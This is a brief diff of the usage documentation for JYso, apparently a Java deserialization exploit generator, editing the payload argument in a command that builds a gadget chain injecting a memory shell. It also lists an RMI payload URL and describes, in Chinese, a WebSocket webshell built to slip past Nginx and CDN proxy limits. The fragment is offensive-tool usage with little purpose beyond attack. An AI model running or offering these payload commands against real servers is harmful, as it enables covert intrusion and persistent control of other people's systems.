@@ -222,7 +222,7 @@ rmi://127.0.0.1:1099/M-MS-RFMSFromThreadF-..#params
 
 + ysoserial
 ```
-java -jar JYso-[version].jar -y -g [Gadget] -p "[E-EX-MS-MemShellClass]" 
+java -jar JYso-[version].jar -y -g [Gadget] -p "[EX-MS-MemShellClass]" 
 ```
 
 * ```cmsMSBYNC```: 绕过Nginx、CDN代理限制的 WebSocket 马，路径`/x`
